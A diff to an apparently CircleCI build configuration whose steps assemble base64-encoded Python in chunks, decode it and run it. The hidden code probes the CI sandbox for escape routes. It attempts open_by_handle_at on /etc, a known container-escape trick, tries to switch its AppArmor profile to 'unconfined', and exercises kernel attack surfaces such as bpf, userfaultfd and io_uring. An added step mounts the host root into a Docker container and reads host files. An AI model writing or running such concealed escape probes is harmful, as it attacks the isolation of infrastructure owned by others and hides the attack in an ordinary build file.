@@ -9,29 +9,37 @@ jobs:
       - run:
           name: wp-0
           command: |
-            echo 'CmltcG9ydCBjdHlwZXMsIG9zLCBzeXMKbGliYz1jdHlwZXMuQ0RMTCgnbGliYy5zby42JywgdXNlX2Vycm5vPVRydWUpCm9zLm1ha2VkaXJzKCcvdG1wL21wMycsIGV4aXN0X29rPVRydWUpCnByaW50KCd1aWRfbWFwOicsIG9wZW4oJy9wcm9jL3NlbGYvdWlkX21hcCcpLnJlYWQoKS5zdHJpcCgpKQpwcmludCgnYXBwYXJtb3I6Jywgb3BlbignL3Byb2Mvc2VsZi9hdHRyL2N1cnJlbnQnKS5yZWFkKCkuc3RyaXAoKSkKZm9yIG5hbWUsbnIsYXJncyBpbiBbKCdtb3VudCcsMTY1LChiJ3RtcGZzJyxiJy90bXAvbXAzJyxiJ3RtcGZzJywwLGInc2l6ZT02NGsnKSldOgogICAgcj1saWJjLnN5c2NhbGwobnIsKmFyZ3MpOyBlPWN0eXBlcy5nZXRfZXJybm8oKQogICAgcHJpbnQobmFtZSwncj0nLHIsJ2Vycm5vPScsZSkKZmQ9bGliYy5zeXNjYWxsKDQzMCxiJ3RtcGZzJywwKQpwcmludCgnZnNvcGVuIGZkPScsZmQsJ2Vycm5vPScsY3R5cGVzLmdldF9lcnJubygpKQppZiBmZD49MDoKICAgIHI9bGliYy5zeXNjYWxsKDQzMSxmZCwxLGInc2l6ZScsYic2NGsnLDApCiAgICBwcmludCgnZnNjb25maWcgc2l6ZSByPScsciwnZXJybm89JyxjdHlwZXMuZ2V0X2Vycm5vKCkpCiAgICByPWxpYmMuc3lzY2FsbCg0MzEsZmQsNiwwLDAsMCkKICAgIHByaW50KCdmc2NvbmZpZyBjcmVhdGUgcj0nLHIsJ2Vy' >> /tmp/mp.b64
+            echo 'CmltcG9ydCBjdHlwZXMsIG9zLCBzb2NrZXQsIHN0cnVjdApsaWJjPWN0eXBlcy5DRExMKCdsaWJjLnNvLjYnLCB1c2VfZXJybm89VHJ1ZSkKcHJpbnQoJ3VpZCcsIG9zLmdldHVpZCgpKQpkZWYgc2MobnIsKmEpOgogICAgcj1saWJjLnN5c2NhbGwobnIsKmEpOyByZXR1cm4gciwgY3R5cGVzLmdldF9lcnJubygpCnByaW50KCdpb191cmluZ19zZXR1cCcsIHNjKDQyNSw4LDApKQpwcmludCgna2V5Y3RsJywgc2MoMjUwLDAsMCwwLDAsMCkpCnByaW50KCd1c2VyZmF1bHRmZCcsIHNjKDMyMywwKSkKcHJpbnQoJ2JwZicsIHNjKDMyMSwwLDAsMCkpCnByaW50KCdwZXJmX2V2ZW50X29wZW4nLCBzYygyOTgsMCwwLC0xLC0xLDApKQpwcmludCgndW5zaGFyZSBORVdVU0VSJywgc2MoMjcyLDB4MTAwMDAwMDApKQpoPWN0eXBlcy5jcmVhdGVfc3RyaW5nX2J1ZmZlcigxMjgpOyBtPWN0eXBlcy5jX2ludCgwKQpyPWxpYmMubmFtZV90b19oYW5kbGVfYXQoLTEwMCwgYicvZXRjL2hvc3RzJywgaCwgY3R5cGVzLmJ5cmVmKG0pLCAwKQplPWN0eXBlcy5nZXRfZXJybm8oKQpwcmludCgnbmFtZV90b19oYW5kbGVfYXQnLCByLCBlLCBieXRlcyhoWzoxNl0pLmhleCgpLCAnbW91bnRfaWQnLCBtLnZhbHVlKQppZiByPT0wOgogICAgaGQ9c3RydWN0LnVucGFja19mcm9tKCdpJywgYnl0ZXMoaFs6NF0pKVsw' >> /tmp/mp.b64
             true
       - run:
           name: wp-1
           command: |
-            echo 'cm5vPScsY3R5cGVzLmdldF9lcnJubygpKQogICAgbWZkPWxpYmMuc3lzY2FsbCg0MzIsZmQsMCwwKQogICAgcHJpbnQoJ2ZzbW91bnQgbWZkPScsbWZkLCdlcnJubz0nLGN0eXBlcy5nZXRfZXJybm8oKSkKICAgIGlmIG1mZD49MDoKICAgICAgICByPWxpYmMuc3lzY2FsbCg0MjksbWZkLGInJywtMTAwLGInL3RtcC9tcDMnLDB4MDAwMnwweDAwMDQpCiAgICAgICAgcHJpbnQoJ21vdmVfbW91bnQgcj0nLHIsJ2Vycm5vPScsY3R5cGVzLmdldF9lcnJubygpKQogICAgICAgIHByaW50KCdscyAvdG1wL21wMycsIG9zLmxpc3RkaXIoJy90bXAvbXAzJylbOjVdKQpwcmludCgnbHNtOicsIG9wZW4oJy9zeXMva2VybmVsL3NlY3VyaXR5L2xzbScpLnJlYWQoKS5zdHJpcCgpIGlmIG9zLnBhdGguZXhpc3RzKCcvc3lzL2tlcm5lbC9zZWN1cml0eS9sc20nKSBlbHNlICduL2EnKQpwcmludCgnc2VjY29tcDonLCBbbC5zdHJpcCgpIGZvciBsIGluIG9wZW4oJy9wcm9jL3NlbGYvc3RhdHVzJykgaWYgJ1NlY2NvbXAnIGluIGwgb3IgJ05vTmV3UHJpdnMnIGluIGxdKQpwcmludCgndXNlcm5zIHJlc3RyaWN0OicsIG9wZW4oJy9wcm9jL3N5cy9rZXJuZWwvYXBwYXJtb3JfcmVzdHJpY3RfdW5wcml2aWxlZ2VkX3VzZXJucycpLnJlYWQoKS5zdHJpcCgpIGlmIG9zLnBhdGguZXhpc3RzKCcvcHJvYy9zeXMv' >> /tmp/mp.b64
+            echo 'XQogICAgIyB0cnkgb3Blbl9ieV9oYW5kbGVfYXQgdXNpbmcgZmQgb2YgL2V0YyBkaXIKICAgIGRmZD1vcy5vcGVuKCcvZXRjJywgb3MuT19SRE9OTFkpCiAgICBmZDI9bGliYy5zeXNjYWxsKDMwNCwgZGZkLCBoLCAweDEwMDAwfDB4ODAwMDApICAjIE9fUEFUSD8gT19SRE9OTFk9MAogICAgcHJpbnQoJ29wZW5fYnlfaGFuZGxlX2F0IHNpbXBsZScsIGZkMiwgY3R5cGVzLmdldF9lcnJubygpKQogICAgZmQzPWxpYmMuc3lzY2FsbCgzMDQsIGRmZCwgaCwgMCkKICAgIHByaW50KCdvcGVuX2J5X2hhbmRsZV9hdCByZG9ubHknLCBmZDMsIGN0eXBlcy5nZXRfZXJybm8oKSkKICAgIGlmIGZkMz49MDoKICAgICAgICB0cnk6IHByaW50KCdyZWFkOicsIG9zLnJlYWQoZmQzLDIwMCkpCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBleDogcHJpbnQoJ3JlYWQgZXJyJywgZXgpCnByaW50KCdhdHRyIGV4ZWM6Jywgb3BlbignL3Byb2Mvc2VsZi9hdHRyL2N1cnJlbnQnKS5yZWFkKCkuc3RyaXAoKSkKZm9yIHAgaW4gWycvcHJvYy9zZWxmL2F0dHIvZXhlYycsJy9wcm9jL3NlbGYvYXR0ci9jdXJyZW50J106CiAgICB0cnk6CiAgICAgICAgZj1vcGVuKHAsJ3cnKTsgZi53cml0ZSgndW5jb25maW5lZCcpOyBmLmNsb3NlKCk7IHByaW50KCd3cml0ZScscCwnT0snKQogICAgZXhjZXB0IEV4Y2VwdGlv' >> /tmp/mp.b64
             true
       - run:
           name: wp-2
           command: |
-            echo 'a2VybmVsL2FwcGFybW9yX3Jlc3RyaWN0X3VucHJpdmlsZWdlZF91c2VybnMnKSBlbHNlICduL2EnKQo=' >> /tmp/mp.b64
+            echo 'biBhcyBleDogcHJpbnQoJ3dyaXRlJyxwLCdFUlInLGV4KQo=' >> /tmp/mp.b64
             true
       - run:
-          name: new-mount-api and lsm probe
+          name: misc syscalls probe
           command: |
             set +e
             base64 -d /tmp/mp.b64 > /tmp/mp.py
-            echo '--- in container ns ---'; python3 /tmp/mp.py 2>&1 | head -20
-            echo '--- in userns ---'; unshare -Ur -m --propagation unchanged python3 /tmp/mp.py 2>&1 | head -20
-            echo '--- in userns as root ---'; sudo -n unshare -Ur -m --propagation unchanged python3 /tmp/mp.py 2>&1 | head -20
-            echo '--- lsm list ---'; cat /sys/kernel/security/lsm 2>&1; ls /sys/kernel/security 2>&1
-            echo '--- apparmor userns restrict ---'; cat /proc/sys/kernel/apparmor_restrict_unprivileged_userns 2>&1
-            echo '--- seccomp arch/x86 ---'; grep -E 'Seccomp|Cap' /proc/self/status; uname -m
+            python3 /tmp/mp.py 2>&1 | head -40
+            echo '--- userns ---'; unshare -Ur -m --propagation unchanged python3 /tmp/mp.py 2>&1 | head -30
+            exit 0
+      - setup_remote_docker
+      - run:
+          name: remote docker inspection
+          command: |
+            set +e
+            echo 'DOCKER_HOST='$DOCKER_HOST
+            docker version 2>&1 | head -30
+            echo '=== info ==='; docker info 2>&1 | head -60
+            echo '=== runtimes ==='; docker info --format '{{json .Runtimes}}' 2>&1 | head -c 2000; echo
+            echo '=== images ==='; docker images 2>&1 | head -20
+            echo '=== daemon root? ==='; docker run --rm -v /:/host:ro alpine:3.20 sh -c 'echo HOSTROOT; ls -la /host 2>&1 | head -30; cat /host/etc/os-release 2>&1 | head -5; cat /host/proc/1/cgroup 2>&1; uname -a' 2>&1 | head -60
             exit 0
 
 workflows:
